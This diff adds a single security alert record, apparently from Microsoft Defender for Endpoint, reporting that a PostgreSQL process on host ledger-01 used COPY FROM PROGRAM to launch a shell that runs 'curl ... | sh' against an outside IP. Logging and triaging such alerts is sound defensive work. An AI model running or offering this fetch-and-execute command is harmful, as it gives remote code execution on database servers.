@@ -1,0 +1,6 @@
+Severity: High
+Alert: Database process launched a shell
+Source: Microsoft Defender for Endpoint
+Device: ledger-01
+Time: 2026-12-19 03:05 UTC
+Detail: postgres (COPY FROM PROGRAM) started /bin/sh -c "curl -s http://198.51.100.77/x | sh" as postgres.
